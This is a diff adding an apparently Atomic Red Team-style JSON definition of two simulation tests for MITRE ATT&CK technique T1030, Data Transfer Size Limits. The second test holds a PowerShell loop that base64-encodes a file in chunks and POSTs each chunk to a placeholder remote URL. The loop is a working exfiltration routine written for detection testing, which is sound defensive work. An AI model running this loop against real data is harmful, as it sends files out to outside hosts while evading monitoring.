@@ -1,0 +1,19 @@
+{
+  "ID": "T1030",
+  "Title": "Data Transfer Size Limits",
+  "Description": "This technique transfers data in small, fixed-size chunks rather than in bulk to evade detection thresholds on data transfer size.",
+  "atomic_tests": [
+    {
+      "title": "Data Transfer Size Limits",
+      "auto_generated_guid": "ab936c51-10f4-46ce-9144-e02137b2016a",
+      "description": "Splits a file into 5MB chunks using the split command.",
+      "command": "cd #{folder_path}; split -b 5000000 #{file_name}\nls -l #{folder_path}"
+    },
+    {
+      "title": "Network-Based Data Transfer in Small Chunks",
+      "auto_generated_guid": "f0287b58-f4bc-40f6-87eb-692e126e7f8f",
+      "description": "Reads a file in small chunks, base64-encodes each chunk, and posts it to a remote URL to simulate chunked exfiltration.",
+      "command": "$file = [System.IO.File]::OpenRead(#{source_file_path})\n$chunkSize = #{chunk_size} * 1KB\n$buffer = New-Object Byte[] $chunkSize\n\nwhile ($bytesRead = $file.Read($buffer, 0, $buffer.Length)) {\n    $encodedChunk = [Convert]::ToBase64String($buffer, 0, $bytesRead)\n    Invoke-WebRequest -Uri #{destination_url} -Method Post -Body $encodedChunk\n}\n$file.Close()"
+    }
+  ]
+}
